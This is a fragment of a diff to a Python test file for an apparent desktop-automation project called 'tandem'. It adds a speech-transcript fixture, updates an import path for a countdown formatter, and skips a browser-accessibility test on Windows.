+            return Heard(words=[Word(w, 0.9, at + 0.3 * i) for at, said in ((1.0, "Welcome to the course."), (7.5, "The answer is forty two."))
+                                for i, w in enumerate(said.split())])
 
     def frames(self, scenes):
         it = iter(scenes)
@@ -5471,7 +5609,7 @@ class KeepAskingTest(unittest.TestCase):
         self.assertEqual(started, ["open the mail and read the newest message"])
 
     def test_long_countdowns_read_as_minutes(self):
-        from tandem.island_art import left_text
+        from tandem.overlay import left_text
         self.assertEqual(left_text(1800), "30:00")
         self.assertEqual(left_text(45), "45")
 
@@ -5551,6 +5689,7 @@ class AfterLongWaitTest(unittest.TestCase):
             self.assertFalse(n(cmd, goal), cmd)
 
 
+@unittest.skipIf(sys.platform == "win32", "Windows browsers tell their windows without this")
 class UnreadableBrowserTest(unittest.TestCase):
     """21 December 2026: Chrome came back after a reboot before OpenView ran, so not one button in it could be read and
     an X thread went in circles. A Chrome started at run time cannot be made readable (chrome://accessibility switches
